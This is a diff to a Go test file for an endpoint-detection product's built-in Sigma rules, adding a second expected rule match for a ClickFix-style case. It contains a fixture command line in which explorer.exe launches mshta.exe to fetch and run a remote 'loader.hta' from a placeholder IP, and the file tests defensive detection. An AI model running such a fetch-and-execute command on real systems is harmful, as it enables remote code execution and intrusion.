@@ -35,8 +35,9 @@ func TestSigma_BuiltinRulesMatch(t *testing.T) {
 			name: "mshta proxy started by explorer",
 			event: processEvent("mshta.exe", `C:\Windows\System32\mshta.exe`, `mshta.exe http://198.51.100.10/loader.hta`,
 				`C:\Windows\explorer.exe`),
-			agentOS:   "windows",
-			wantRules: []string{"edr-014"},
+			agentOS: "windows",
+			// Also matches edr-023 (ClickFix / remote payload launched from explorer).
+			wantRules: []string{"edr-014", "edr-023"},
 		},
 		{
 			name: "encoded PowerShell",
